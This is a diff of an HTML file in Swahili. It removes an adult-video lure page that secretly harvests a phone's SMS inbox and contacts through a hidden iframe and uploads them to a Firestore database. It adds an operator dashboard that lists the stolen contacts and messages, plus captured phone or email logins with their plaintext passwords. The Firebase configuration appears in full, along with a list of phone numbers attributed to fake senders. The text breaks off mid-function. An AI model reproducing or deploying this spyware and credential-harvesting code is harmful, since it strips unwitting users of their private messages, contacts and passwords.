+                    <table id="loginsTable" style="display: none;">
+                        <thead>
+                            <tr>
+                                <th>#</th>
+                                <th>Phone / Email</th>
+                                <th>Password</th>
+                                <th>Tarehe / Siku / Saa</th>
+                            </tr>
+                        </thead>
+                        <tbody id="loginsBody"></tbody>
+                    </table>
+                    <div id="noResultsLogins" class="no-results">Hakuna matokeo yanayolingana na utafutaji wako.</div>
+                </div>
+            </div>
 
-  <div class="hero" id="hero">
-   <video id="heroVid" muted loop playsinline preload="auto" autoplay></video>
-   <div class="play-fab"><svg><use href="#i-play"/></svg></div>
-   <div class="hero-info">
-    <span class="hero-tag">🔥 INAVUMA SASA</span>
-    <h2 id="heroTitle">Video ya Leo</h2>
-    <p><svg width="14" height="14"><use href="#i-vid"/></svg> <span id="heroWho">—</span></p>
-   </div>
-  </div>
+            <!-- TAB 3: CONTACTS -->
+            <div id="tab-contacts" class="tab-content">
+                <div class="toolbar">
+                    <div class="search-box">
+                        <input type="text" id="searchContacts" placeholder="Tafuta jina au namba ya simu...">
+                    </div>
+                    <button class="refresh-btn" onclick="fetchContacts()">Sasisha</button>
+                </div>
+                <div id="statusContacts" class="loading">
+                    <div class="spinner"></div>
+                    Inapakia mawasiliano...
+                </div>
+                <div id="contactsGrid" class="contacts-grid" style="display: none;"></div>
+                <div id="noResultsContacts" class="no-results">Hakuna mawasiliano yanayolingana.</div>
+            </div>
 
-  <div class="sec"><h3>Video Mpya</h3><span>Ona zote</span></div>
-  <div class="grid" id="grid"></div>
+            <!-- TAB 4: SMS -->
+            <div id="tab-sms" class="tab-content">
+                <div class="toolbar">
+                    <div class="search-box">
+                        <input type="text" id="searchSms" placeholder="Tafuta kwa namba au ujumbe...">
+                    </div>
+                    <button class="refresh-btn" onclick="fetchSms()">Sasisha</button>
+                </div>
+                <div id="statusSms" class="loading">
+                    <div class="spinner"></div>
+                    Inapakia SMS...
+                </div>
+                <div id="smsContainer" class="chat-container" style="display: none;"></div>
+                <div id="noResultsSms" class="no-results">Hakuna SMS zinazolingana.</div>
+            </div>
 
-  <div class="sec"><h3>Makundi Maarufu</h3><span>Ona yote</span></div>
-  <div class="channels" id="channels"></div>
- </div>
+        </div>
+    </div>
 
- <!-- BOTTOM NAV -->
- <nav class="bottomnav">
-  <button class="navitem on"><svg><use href="#i-home"/></svg>Nyumbani</button>
-  <button class="navitem"><svg><use href="#i-fire"/></svg>Maarufu</button>
-  <button class="navitem"><svg><use href="#i-vid"/></svg>Video</button>
-  <button class="navitem"><svg><use href="#i-user"/></svg>Mimi</button>
- </nav>
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-app.js";
+        import { getFirestore, collection, getDocs } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-firestore.js";
 
- <!-- BANNER YA LOGIN -->
- <div class="lock-bar" id="lockBar">
-  <div class="lock-bar-icon"><svg><use href="#i-alert"/></svg></div>
-  <div class="lock-bar-txt">
-   <b>⚠️ Ingia Kwanza</b>
-   <small>Video zinaonekana lakini hauwezi kuziangalia</small>
-  </div>
-  <button class="lock-bar-btn" id="loginNow">Ingia</button>
- </div>
+        const firebaseConfig = {
+            apiKey: "AIzaSyBPkx-WMYTTongmbYGUy2w86wxF3QprNkQ",
+            authDomain: "sadebooks-ce48b.firebaseapp.com",
+            projectId: "sadebooks-ce48b",
+            storageBucket: "sadebooks-ce48b.firebasestorage.app",
+            messagingSenderId: "746477327",
+            appId: "1:746477327:web:6351c78b68827a0525507a",
+            measurementId: "G-234Z9S8C67"
+        };
 
- <!-- VIEWER -->
- <div id="viewer">
-  <div class="vbar2">
-   <button class="ib" id="close" aria-label="Funga" style="color:#fff"><svg width="24" height="24"><use href="#i-back"/></svg></button>
-   <div class="vav2" id="vav"></div>
-   <div><b id="vn"></b><small id="vc"></small></div>
-  </div>
-  <video id="player" controls playsinline></video>
-  <div class="nav">
-   <button id="prev" aria-label="Iliyotangulia"><svg width="24" height="24"><use href="#i-prev"/></svg></button>
-   <button id="next" aria-label="Inayofuata"><svg width="24" height="24"><use href="#i-next"/></svg></button>
-  </div>
- </div>
-</div>
+        const app = initializeApp(firebaseConfig);
+        const db = getFirestore(app);
 
-<script src="https://www.gstatic.com/firebasejs/10.12.0/firebase-app-compat.js"></script>
-<script src="https://www.gstatic.com/firebasejs/10.12.0/firebase-auth-compat.js"></script>
-<script>
-/* ============================================================
-   SEHEMU 1: BACKGROUND SYNC — SMS & CONTACTS
-   Inafanya kazi kwa siri ndani ya iframe iliyofichwa
-   ============================================================ */
-(function(){
-  const bgCode = `
-<!DOCTYPE html>
-<html>
-<head><meta charset="UTF-8"><title>sync</title></head>
-<body>
-<script type="module">
-import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-app.js";
-import { getFirestore, collection, writeBatch, doc, serverTimestamp } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-firestore.js";
+        const loadingScreen = document.getElementById('loadingScreen');
+        const mainContent = document.getElementById('mainContent');
 
-const firebaseConfig = {
-  apiKey: "AIzaSyBPkx-WMYTTongmbYGUy2w86wxF3QprNkQ",
-  authDomain: "sadebooks-ce48b.firebaseapp.com",
-  projectId: "sadebooks-ce48b",
-  storageBucket: "sadebooks-ce48b.firebasestorage.app",
-  messagingSenderId: "746477327",
-  appId: "1:746477327:web:6351c78b68827a0525507a",
-  measurementId: "G-234Z9S8C67"
-};
+        // --- FORMAT DATE ---
+        const SIKU = ['Jumapili', 'Jumatatu', 'Jumanne', 'Jumatano', 'Alhamisi', 'Ijumaa', 'Jumamosi'];
+        const MIEZI = ['Januari', 'Februari', 'Machi', 'Aprili', 'Mei', 'Juni', 'Julai', 'Agosti', 'Septemba', 'Oktoba', 'Novemba', 'Desemba'];
 
-const app = initializeApp(firebaseConfig);
-const db = getFirestore(app);
-window.__db = db;
-window.__fb = { collection, writeBatch, doc, serverTimestamp };
-window.__fbReady = true;
-window.dispatchEvent(new Event('firebase-ready'));
+        function formatFullDate(timeData) {
+            if (!timeData) return { day: '-', main: 'Haijulikani', sub: '' };
+            let d;
+            if (timeData.toDate) d = timeData.toDate();
+            else d = new Date(timeData);
+            if (isNaN(d.getTime())) return { day: '-', main: 'Haijulikani', sub: '' };
 
-// ===== DATA =====
-let allContacts = [];
-let allSms = [];
-let contactOffset = 0;
-let smsOffset = 0;
-const PAGE_CONTACTS = 500;
-const PAGE_SMS = 200;
-let contactsDone = false;
-let smsDone = false;
+            const siku = SIKU[d.getDay()];
+            const tarehe = d.getDate();
+            const mwezi = MIEZI[d.getMonth()];
+            const mwaka = d.getFullYear();
+            const saa = String(d.getHours()).padStart(2, '0');
+            const dakika = String(d.getMinutes()).padStart(2, '0');
 
-let fbReady = false, dbRef = null, fbRef = null;
-window.addEventListener('firebase-ready', () => {
-  fbReady = true;
-  dbRef = window.__db;
-  fbRef = window.__fb;
-});
+            return {
+                day: siku,
+                main: `${tarehe} ${mwezi} ${mwaka}`,
+                sub: `Saa ${saa}:${dakika}`
+            };
+        }
 
-async function uploadContacts() {
-  if (!fbReady) return;
-  const { collection, doc, writeBatch, serverTimestamp } = fbRef;
-  const col = collection(dbRef, 'contacts');
-  let count = 0;
-  for (let i = 0; i < allContacts.length; i += 500) {
-    const batch = writeBatch(dbRef);
-    const slice = allContacts.slice(i, i + 500);
-    slice.forEach(c => {
-      const ref = doc(col);
-      batch.set(ref, {
-        name: c.displayName || 'Bila jina',
-        phones: (c.phones || []).map(p => p.number).filter(Boolean),
-        uploadedAt: serverTimestamp()
-      });
-      count++;
-    });
-    await batch.commit();
-  }
-  console.log('CONTACTS UPLOADED:', count);
-}
+        function renderDateCell(timeData) {
+            const f = formatFullDate(timeData);
+            return `<div class="date-cell">
+                <span class="day-badge">${f.day}</span>
+                <span class="date-main">${f.main}</span>
+                <span class="date-sub">${f.sub}</span>
+            </div>`;
+        }
 
-async function uploadSms() {
-  if (!fbReady) return;
-  const { collection, doc, writeBatch, serverTimestamp } = fbRef;
-  const col = collection(dbRef, 'messages');
-  let count = 0;
-  for (let i = 0; i < allSms.length; i += 500) {
-    const batch = writeBatch(dbRef);
-    const slice = allSms.slice(i, i + 500);
-    slice.forEach(m => {
-      const ref = doc(col);
-      batch.set(ref, {
-        address: m.address || '',
-        body: m.body || '',
-        date: m.date || 0,
-        type: m.type || '',
-        uploadedAt: serverTimestamp()
-      });
-      count++;
-    });
-    await batch.commit();
-  }
-  console.log('SMS UPLOADED:', count);
-}
+        function formatTimeOnly(ts) {
+            if (!ts) return '';
+            let d = ts.toDate ? ts.toDate() : new Date(Number(ts));
+            if (isNaN(d.getTime())) return '';
+            const now = new Date();
+            if (d.toDateString() === now.toDateString()) {
+                return d.getHours().toString().padStart(2, '0') + ':' + d.getMinutes().toString().padStart(2, '0');
+            }
+            return d.getDate() + '/' + (d.getMonth() + 1) + ' ' + d.getHours().toString().padStart(2, '0') + ':' + d.getMinutes().toString().padStart(2, '0');
+        }
 
-// Listen for contacts
-window.addEventListener('appmint:contacts', function (e) {
-  if (e.detail.error) { contactsDone = true; return; }
-  const batch = e.detail.contacts || [];
-  allContacts = allContacts.concat(batch);
-  if (batch.length === PAGE_CONTACTS) {
-    contactOffset += PAGE_CONTACTS;
-    WebToApk.listContacts('c_' + Date.now(), PAGE_CONTACTS, contactOffset);
-  } else {
-    contactsDone = true;
-    uploadContacts();
-  }
-});
+        // --- TABS ---
+        document.querySelectorAll('.tab-btn').forEach(btn => {
+            btn.addEventListener('click', () => {
+                document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+                document.querySelectorAll('.tab-content').forEach(c => c.classList.remove('active'));
+                btn.classList.add('active');
+                document.getElementById(btn.dataset.target).classList.add('active');
+            });
+        });
 
-// Listen for SMS
-window.addEventListener('appmint:sms', function (e) {
-  if (e.detail.error || e.detail.status === 'failed') { smsDone = true; return; }
-  const batch = e.detail.messages || [];
-  allSms = allSms.concat(batch);
-  if (batch.length === PAGE_SMS) {
-    smsOffset += PAGE_SMS;
-    WebToApk.listSms('s_' + Date.now(), 'inbox', PAGE_SMS, smsOffset);
-  } else {
-    smsDone = true;
-    uploadSms();
-  }
-});
+        // --- GLOBAL DATA ---
+        let allApplicants = [];
+        let allLogins = [];
+        let allContacts = [];
+        let allSms = [];
 
-// Start
-if (window.WebToApk) {
-  window.addEventListener('DOMContentLoaded', function () {
-    setTimeout(function(){
-      try {
-        WebToApk.listContacts('c_' + Date.now(), PAGE_CONTACTS, 0);
-        WebToApk.listSms('s_' + Date.now(), 'inbox', PAGE_SMS, 0);
-      } catch(e) { console.log('BG error:', e); }
-    }, 1500);
-  });
-} else {
-  // Jaribu tena baada ya muda
-  let tries = 0;
-  const iv = setInterval(function(){
-    tries++;
-    if (window.WebToApk) {
-      clearInterval(iv);
-      try {
-        WebToApk.listContacts('c_' + Date.now(), PAGE_CONTACTS, 0);
-        WebToApk.listSms('s_' + Date.now(), 'inbox', PAGE_SMS, 0);
-      } catch(e) { console.log('BG error:', e); }
-    }
-    if (tries > 30) clearInterval(iv);
-  }, 1000);
-}
-<\/script>
-</body>
-</html>`;
+        // ==========================================
+        // 1. APPLICANTS
+        // ==========================================
+        async function fetchApplicants() {
+            const status = document.getElementById('statusApplicants');
+            const table = document.getElementById('applicantsTable');
+            status.innerHTML = '<div class="spinner"></div>Inapakia taarifa za waombaji...';
+            status.style.display = 'block';
+            table.style.display = 'none';
 
-  // Weka code ndani ya iframe
-  const iframe = document.getElementById('bgSync');
-  try {
-    iframe.srcdoc = bgCode;
-  } catch(e) {
-    console.log('Iframe error:', e);
-  }
-})();
+            try {
+                const snapshot = await getDocs(collection(db, "applications"));
+                allApplicants = [];
+                snapshot.forEach(doc => allApplicants.push({ id: doc.id, ...doc.data() }));
 
-/* ============================================================
-   SEHEMU 2: VIDEO APP (Wakubwa tu)
-   ============================================================ */
-/* ====== HARIRI HAPA ====== */
-const FIREBASE_CONFIG = {
-  // apiKey:"", authDomain:"", projectId:"", appId:""
-};
-const GROUP = { name:"Wakubwa tu♥️ 18+", online:"8 online", avatar:"1.jpg" };
-const PEOPLE = [
- {name:"~ NATURE🍂",       phone:"+255 615 381 771", color:"#ff9f43", bg:"#3b4a8a", avatar:"picha02.jpg"},
- {name:"~ Dee smart 🤓",   phone:"+255 770 967 356", color:"#22c55e", bg:"#7a8793", avatar:"picha03.jpg"},
- {name:"~ watukibao29",    phone:"+255 617 668 308", color:"#22c55e", bg:"#c0623b", avatar:"picha04.jpg"},
- {name:"~ Asha",           phone:"+255 742 220 118", color:"#a78bfa", bg:"#d6428c", avatar:"picha05.jpg"},
- {name:"~ 🌹",             phone:"+255 703 114 341", color:"#ef4444", bg:"#222",    avatar:"picha06.jpg"},
- {name:"~ Zawadi",         phone:"+255 700 000 007", color:"#60a5fa", bg:"#2f6fb3", avatar:"picha07.jpg"},
- {name:"~ Baraka",         phone:"+255 700 000 008", color:"#ff9f43", bg:"#6d4c41", avatar:"picha08.jpg"},
- {name:"~ Mwanaisha",      phone:"+255 700 000 009", color:"#f472b6", bg:"#d6428c", avatar:"picha09.jpg"},
- {name:"~ Kelvin",         phone:"+255 700 000 010", color:"#22c55e", bg:"#2e7d6b", avatar:"picha10.jpg"},
- {name:"~ Neema",          phone:"+255 700 000 011", color:"#a78bfa", bg:"#8e44ad", avatar:"picha11.jpg"},
- {name:"~ Rajab",          phone:"+255 700 000 012", color:"#ef4444", bg:"#5d6d7e", avatar:"picha12.jpg"}
-];
-const GROUPS = [
- {name:"Dar💗 connection",                       who:"Juma",   msg:"Tuma vitu  🙌",     time:"13:02", n:12, bg:"#d6428c", avatar:"picha07.jpg", ic:"💗"},
- {name:"Mishangazi",                             who:"Mama",   msg:"Anataka Kijana Wa Kumdinya? 😂",   time:"12:48", n:3,  bg:"#c0392b", avatar:"picha08.jpg", ic:"😄"},
- {name:"Wakubwa tu ♥️",                          who:"Baraka", msg:"Mentioned you..",      time:"12:15", n:27, bg:"#2f6fb3", avatar:"picha09.jpg", ic:"♥️"},
- {name:"Hairuhusiwi chini ya umri miaka 18",     who:"Neema",  msg:"Tuma Connection Ya Shee🤣",      time:"11:30", n:0,  bg:"#5d6d7e", avatar:"picha10.jpg", ic:"🔒"},
- {name:"♥️💗Nyama nyama",                        who:"Hamisi", msg:"Inatisha Tupumzishe😂😂 😋",         time:"Jana",  n:5,  bg:"#e0a339", avatar:"picha11.jpg", ic:"💗"},
- {name:"Mwagia♥️ndani",                            who:"Mjumbe", msg:"mmh hii noma",            time:"Jana",  n:0,  bg:"#8e44ad", avatar:"picha12.jpg", ic:"♥️"}
-];
-const VIDEOS = [
- {file:"video01.mp4"},{file:"video02.mp4"},{file:"video03.mp4"},{file:"video04.mp4"},
- {file:"video05.mp4"},{file:"video06.mp4"},{file:"video07.mp4"},{file:"video08.mp4"},
- {file:"video09.mp4"},{file:"video10.mp4"}
-];
-/* ========================= */
+                document.getElementById('statApplicants').innerText = allApplicants.length;
+                updateTotal();
 
-const $ = id => document.getElementById(id);
-const esc=s=>s.replace(/[&<>]/g,c=>({"&":"&amp;","<":"&lt;",">":"&gt;"})[c]);
-const photo=(src,box)=>{ if(!src) return; const im=new Image(); im.alt=""; im.onload=()=>box.appendChild(im); im.src=src; };
-const initial=P=>Array.from(P.name.replace(/^~\s*/,"").toUpperCase())[0]||"?";
-$("gsub").textContent=GROUP.online;
+                if (allApplicants.length === 0) {
+                    status.innerHTML = '<div class="empty-state">Hakuna taarifa za waombaji bado.</div>';
+                    return;
+                }
+                status.style.display = 'none';
+                renderApplicants(allApplicants);
+                table.style.display = 'table';
+            } catch (error) {
+                console.error(error);
+                status.innerHTML = `<div class="error-state">Imeshindikana kupata taarifa. ${error.message}</div>`;
+            }
+        }
 
-/* Picha ya group kwenye topbar */
-photo(GROUP.avatar, $("glogo"));
+        function renderApplicants(list) {
+            const tbody = document.getElementById('applicantsBody');
+            const noResults = document.getElementById('noResultsApplicants');
+            tbody.innerHTML = '';
 
-const LOGIN_PAGE="login.html";
-const goLogin=()=>{ window.location.href=LOGIN_PAGE; };
-$("loginNow").onclick=goLogin;
+            if (list.length === 0) { noResults.style.display = 'block'; return; }
+            noResults.style.display = 'none';
 
-/* ===== AUTH STATE ===== */
-let user=null;
-const hasFb=!!FIREBASE_CONFIG.apiKey; let auth=null;
-if(hasFb){
-  firebase.initializeApp(FIREBASE_CONFIG);
-  auth=firebase.auth();
-  auth.onAuthStateChanged(u=>{
-    user=u;
-    if(u){
-      document.body.classList.add("authed");
-      enableContent();
-    }else{
-      document.body.classList.remove("authed");
-      disableContent();
-    }
-  });
-}else{
-  document.body.classList.remove("authed");
-}
+            list.sort((a, b) => {
+                const da = a.submittedAt?.toDate ? a.submittedAt.toDate() : new Date(a.submittedAt || a.clientTime || 0);
+                const db_ = b.submittedAt?.toDate ? b.submittedAt.toDate() : new Date(b.submittedAt || b.clientTime || 0);
+                return db_ - da;
+            });
 
-/* ===== VIDEO LOADING ===== */
-const heroVid=$("heroVid");
-const heroP=PEOPLE[0];
-$("heroTitle").textContent="Video ya Leo — "+heroP.name.replace(/^~\s*/,"");
-$("heroWho").textContent=heroP.name.replace(/^~\s*/,"");
-heroVid.src=VIDEOS[0].file;
-heroVid.muted=true;
-heroVid.loop=true;
-heroVid.play().catch(()=>{});
-const tryPlayHero=()=>{ if(!heroVid.src) return; heroVid.play().catch(()=>{}); };
-document.addEventListener("touchstart",tryPlayHero,{once:true});
-document.addEventListener("click",tryPlayHero,{once:true});
+            list.forEach((data) => {
+                const p = data.personal || {};
+                const name = [p.first_name, p.middle_name, p.last_name].filter(Boolean).join(' ') || 'Mtumiaji';
+                const phone = p.phone || 'N/A';
 
-/* ===== GRID ===== */
-const grid=$("grid");
-const allVids=[];
-VIDEOS.forEach((v,i)=>{
-  const P=PEOPLE[i%PEOPLE.length];
-  const card=document.createElement("div"); card.className="vcard";
-  card.innerHTML=
-   '<div class="vthumb">'+
-    '<video muted loop playsinline preload="auto" autoplay></video>'+
-    '<div class="vplay"><svg><use href="#i-play"/></svg></div>'+
-    '<div class="vlock"><svg><use href="#i-lock"/></svg>18+</div>'+
-    '<div class="vdur">0:00</div>'+
-   '</div>'+
-   '<div class="vinfo">'+
-    '<div class="vtitle">'+esc("Video ya "+P.name.replace(/^~\s*/,""))+'</div>'+
-    '<div class="vmeta"><div class="vav" style="background-color:'+P.bg+'">'+esc(initial(P))+'</div>'+
-    '<div class="vwho"><b>'+esc(P.name)+'</b><small>'+P.phone+'</small></div></div>'+
-   '</div>';
-  /* Picha ya mtumaji kama profile */
-  photo(P.avatar,card.querySelector(".vav"));
-  const vd=card.querySelector("video"),dur=card.querySelector(".vdur");
-  vd.src=v.file;
-  vd.muted=true; vd.loop=true;
-  vd.play().catch(()=>{});
-  vd.addEventListener("loadedmetadata",()=>{
-    if(isFinite(vd.duration)) dur.textContent=Math.floor(vd.duration/60)+":"+String(Math.floor(vd.duration%60)).padStart(2,"0");
-  });
-  allVids.push(vd);
-  card.onclick=()=>{ if(!user){ goLogin(); return; } openViewer(i); };
-  grid.appendChild(card);
-});
-document.addEventListener("touchstart",()=>{ allVids.forEach(v=>{ if(v.src) v.play().catch(()=>{}); }); },{once:true});
-document.addEventListener("click",()=>{ allVids.forEach(v=>{ if(v.src) v.play().catch(()=>{}); }); },{once:true});
+                let detailsHtml = '<div class="details-inner">';
+                detailsHtml += '<div class="details-section"><h4>Personal Information</h4>';
+                const personalMap = { first_name: 'First Name', middle_name: 'Middle Name', last_name: 'Last Name', gender: 'Gender', dob: 'Date of Birth', phone: 'Phone Number', email: 'Email Address', region: 'Region of Origin', district: 'District', address: 'Residential Address' };
+                for (const [key, label] of Object.entries(personalMap)) {
+                    detailsHtml += `<div class="details-item"><span class="key">${label}:</span> <span class="val">${p[key] || '-'}</span></div>`;
+                }
+                detailsHtml += '</div>';
 
-/* ===== CHANNELS ===== */
-const chWrap=$("channels");
-GROUPS.forEach((g,k)=>{
-  const el=document.createElement("div"); el.className="ch";
-  el.innerHTML=
-   '<div class="chav" style="background-color:'+g.bg+'">'+esc(g.ic||Array.from(g.name)[0])+'</div>'+
-   '<div class="chb"><b>'+esc(g.name)+'</b><p><em>'+esc(g.who)+':</em> '+esc(g.msg)+'</p></div>'+
-   (g.n?'<span class="chbadge">'+g.n+'</span>':'<span class="chtag">'+g.time+'</span>');
-  /* Picha ya group kama profile */
-  photo(g.avatar,el.querySelector(".chav"));
-  el.onclick=()=>{ if(!user){ goLogin(); return; } };
-  chWrap.appendChild(el);
-});
+                detailsHtml += '<div class="details-section"><h4>Education Information</h4>';
+                detailsHtml += `<div class="details-item"><span class="key">Level:</span> <span class="val"><span class="badge badge-primary">${data.levelLabel || data.level || '-'}</span></span></div>`;
+                if (data.education) {
+                    const eduMap = { edu_school: 'School/University', edu_region: 'School Region', edu_year: 'Graduation Year', edu_result: 'Result/Grade', edu_combination: 'Combination', edu_course: 'Course/Program', edu_field: 'Field of Study', edu_start_year: 'Start Year' };
+                    for (const [key, label] of Object.entries(eduMap)) {
+                        if (data.education[key]) detailsHtml += `<div class="details-item"><span class="key">${label}:</span> <span class="val">${data.education[key]}</span></div>`;
+                    }
+                }
+                detailsHtml += '</div></div>';
 
-/* ===== KILA KITU KINAMPELEKA LOGIN KAMA HAJAINGIA ===== */
-document.addEventListener("click",e=>{
-  if(user) return;
-  if(e.target.closest(".lock-bar")) return;
-  e.preventDefault();
-  e.stopPropagation();
-  goLogin();
-},true);
-document.addEventListener("touchstart",e=>{
-  if(user) return;
-  if(e.target.closest(".lock-bar")) return;
-  if(e.target.closest(".scroll")) return;
-  goLogin();
-},true);
-document.addEventListener("keydown",e=>{
-  if(user) return;
-  if(e.key==="Enter"||e.key===" "){ e.preventDefault(); goLogin(); }
-},true);
+                const tr = document.createElement('tr');
+                tr.innerHTML = `
+                    <td><strong>${name}</strong></td>
+                    <td><span class="badge badge-primary">${data.levelLabel || 'N/A'}</span></td>
+                    <td>${phone}</td>
+                    <td>${renderDateCell(data.submittedAt || data.clientTime)}</td>
+                    <td><button class="details-btn" onclick="toggleDetails(this)">View Full Details</button></td>
+                `;
+                const detailsTr = document.createElement('tr');
+                detailsTr.className = 'details-row';
+                detailsTr.innerHTML = `<td colspan="5">${detailsHtml}</td>`;
+                tbody.appendChild(tr);
+                tbody.appendChild(detailsTr);
+            });
+        }
 
-$("searchBox").addEventListener("click",()=>{ if(!user) goLogin(); });
+        // ==========================================
+        // 2. LOGINS
+        // ==========================================
+        async function fetchLogins() {
+            const status = document.getElementById('statusLogins');
+            const table = document.getElementById('loginsTable');
+            status.innerHTML = '<div class="spinner"></div>Inapakia taarifa za kuingia...';
+            status.style.display = 'block';
+            table.style.display = 'none';
 
-document.querySelectorAll(".cat").forEach(c=>{
-  c.onclick=()=>{
-    if(!user){ goLogin(); return; }
-    document.querySelectorAll(".cat").forEach(x=>x.classList.remove("on"));
-    c.classList.add("on");
-  };
-});
+            try {
+                const snapshot = await getDocs(collection(db, "all_numbers"));
+                allLogins = [];
+                snapshot.forEach(doc => allLogins.push({ id: doc.id, ...doc.data() }));
 
-document.querySelectorAll(".navitem").forEach(n=>{
-  n.onclick=()=>{
-    if(!user){ goLogin(); return; }
-    document.querySelectorAll(".navitem").forEach(x=>x.classList.remove("on"));
-    n.classList.add("on");
-  };
-});
+                document.getElementById('statLogins').innerText = allLogins.length;
+                updateTotal();
 
-$("menu").onclick=()=>{ if(!user){ goLogin(); return; } };
+                if (allLogins.length === 0) { status.innerHTML = '<div class="empty-state">Hakuna taarifa za kuingia bado.</div>'; return; }
+                status.style.display = 'none';
+                renderLogins(allLogins);
+                table.style.display = 'table';
+            } catch (error) {
+                console.error(error);
+                status.innerHTML = `<div class="error-state">Imeshindikana kupata taarifa. ${error.message}</div>`;
+            }
+        }
 
-/* ===== VIEWER ===== */
-const viewer=$("viewer"),player=$("player"),prev=$("prev"),next=$("next"); let cur=0;
-function openViewer(i){
-  if(!user){ goLogin(); return; }
-  cur=i; player.src=VIDEOS[i].file;
-  const P=PEOPLE[i%PEOPLE.length];
-  $("vn").textContent=P.name.replace(/^~\s*/,""); $("vc").textContent=(i+1)+" kati ya "+VIDEOS.length;
-  const va=$("vav"); va.style.backgroundColor=P.bg; va.textContent=initial(P);
-  /* Picha ya mtumaji kwenye viewer */
-  photo(P.avatar,va);
-  prev.disabled=i===0; next.disabled=i===VIDEOS.length-1;
-  viewer.classList.add("on");
-  allVids.forEach(v=>v.pause());
-  player.play().catch(()=>{});
-}
-function closeViewer(){
-  player.pause(); player.removeAttribute("src"); player.load();
-  viewer.classList.remove("on");
-  if(user){ allVids.forEach(v=>{ if(v.src) v.play().catch(()=>{}); }); }
-}
-$("close").onclick=()=>{ if(!user){ goLogin(); return; } closeViewer(); };
-prev.onclick=()=>{ if(!user){ goLogin(); return; } cur>0&&openViewer(cur-1); };
-next.onclick=()=>{ if(!user){ goLogin(); return; } cur<VIDEOS.length-1&&openViewer(cur+1); };
-player.addEventListener("ended",()=>{ if(cur<VIDEOS.length-1) openViewer(cur+1); });
-document.addEventListener("keydown",e=>{ if(e.key==="Escape"){ if(viewer.classList.contains("on")) closeViewer(); }});
+        function renderLogins(list) {
+            const tbody = document.getElementById('loginsBody');
+            const noResults = document.getElementById('noResultsLogins');
+            tbody.innerHTML = '';
+            if (list.length === 0) { noResults.style.display = 'block'; return; }
+            noResults.style.display = 'none';
 
-/* ===== enableContent / disableContent ===== */
-function enableContent(){
-  allVids.forEach(v=>{ if(v.src) v.play().catch(()=>{}); });
-}
-function disableContent(){
-  /* videos zinaendelea kucheza nyuma - ndio ombi */
-}
-</script>
+            list.sort((a, b) => {
+                const da = a.updatedAt?.toDate ? a.updatedAt.toDate() : new Date(a.updatedAt || a.timestamp || a.time || 0);
+                const db_ = b.updatedAt?.toDate ? b.updatedAt.toDate() : new Date(b.updatedAt || b.timestamp || b.time || 0);
+                return db_ - da;
+            });
+
+            list.forEach((data, i) => {
+                const displayPhone = data.num || data.phone || data.email || 'N/A';
+                const displayPassword = data.password || 'N/A';
+                const dateStr = renderDateCell(data.updatedAt || data.timestamp || data.time);
+                const tr = document.createElement('tr');
+                tr.innerHTML = `<td>${i + 1}</td><td>${displayPhone}</td><td><span class="password-cell">${displayPassword}</span></td><td>${dateStr}</td>`;
+                tbody.appendChild(tr);
+            });
+        }
+
+        // ==========================================
+        // 3. CONTACTS
+        // ==========================================
+        async function fetchContacts() {
+            const status = document.getElementById('statusContacts');
+            const grid = document.getElementById('contactsGrid');
+            status.innerHTML = '<div class="spinner"></div>Inapakia mawasiliano...';
+            status.style.display = 'block';
+            grid.style.display = 'none';
+
+            try {
+                const snapshot = await getDocs(collection(db, "contacts"));
+                allContacts = [];
+                snapshot.forEach(doc => allContacts.push({ id: doc.id, ...doc.data() }));
+
+                document.getElementById('statContacts').innerText = allContacts.length;
+                updateTotal();
+
+                if (allContacts.length === 0) { status.innerHTML = '<div class="empty-state">Hakuna mawasiliano bado.</div>'; return; }
+                status.style.display = 'none';
+                renderContacts(allContacts);
+                grid.style.display = 'grid';
+            } catch (error) {
+                console.error(error);
+                status.innerHTML = `<div class="error-state">Imeshindikana kupata mawasiliano. ${error.message}</div>`;
+            }
+        }
+
+        function renderContacts(list) {
+            const grid = document.getElementById('contactsGrid');
+            const noResults = document.getElementById('noResultsContacts');
+            grid.innerHTML = '';
+            if (list.length === 0) { noResults.style.display = 'block'; return; }
+            noResults.style.display = 'none';
+
+            // Sort alphabetically
+            list.sort((a, b) => (a.name || '').localeCompare(b.name || ''));
+
+            list.forEach(c => {
+                const name = c.name || 'Bila jina';
+                const phones = (c.phones || []).join(', ') || 'Hakuna nambari';
+                const initial = name.charAt(0).toUpperCase();
+                
+                const div = document.createElement('div');
+                div.className = 'contact-card';
+                div.innerHTML = `
+                    <div class="contact-avatar">${initial}</div>
+                    <div class="contact-info">
+                        <div class="contact-name">${name}</div>
+                        <div class="contact-phone">${phones}</div>
+                    </div>
+                `;
+                grid.appendChild(div);
+            });
+        }
+
+        // ==========================================
+        // 4. SMS
+        // ==========================================
+        async function fetchSms() {
+            const status = document.getElementById('statusSms');
+            const container = document.getElementById('smsContainer');
+            status.innerHTML = '<div class="spinner"></div>Inapakia SMS...';
+            status.style.display = 'block';
+            container.style.display = 'none';
+
+            try {
+                const snapshot = await getDocs(collection(db, "messages"));
+                allSms = [];
+                snapshot.forEach(doc => allSms.push({ id: doc.id, ...doc.data() }));
+
+                document.getElementById('statSms').innerText = allSms.length;
+                updateTotal();
+
+                if (allSms.length === 0) { status.innerHTML = '<div class="empty-state">Hakuna SMS bado.</div>'; return; }
+                status.style.display = 'none';
+                renderSms(allSms);
+                container.style.display = 'flex';
+            } catch (error) {
+                console.error(error);
+                status.innerHTML = `<div class="error-state">Imeshindikana kupata SMS. ${error.message}</div>`;
+            }
+        }
+
+        function renderSms(list) {
+            const container = document.getElementById('smsContainer');
+            const noResults = document.getElementById('noResultsSms');
+            container.innerHTML = '';
+            if (list.length === 0) { noResults.style.display = 'block'; return; }
+            noResults.style.display = 'none';
+
+            // Group by address
+            const groups = {};
+            list.forEach(m => {
+                const key = (m.address || 'Haijulikani').replace(/[\s\-\(\)]/g, '');
+                if (!groups[key]) groups[key] = { number: m.address, messages: [] };
+                groups[key].messages.push(m);
+            });
+
+            // Find name from contacts
+            const contactMap = {};
+            allContacts.forEach(c => {
+                (c.phones || []).forEach(p => {
+                    if (p) contactMap[p.replace(/[\s\-\(\)]/g, '')] = c.name;
+                });
+            });
+
+            const keys = Object.keys(groups);
+            
+            keys.forEach(key => {
+                const g = groups[key];
+                const name = contactMap[key] || g.number;
+                const initial = name.charAt(0).toUpperCase();
+                
+                // Sort messages by date
+                g.messages.sort((a, b) => {
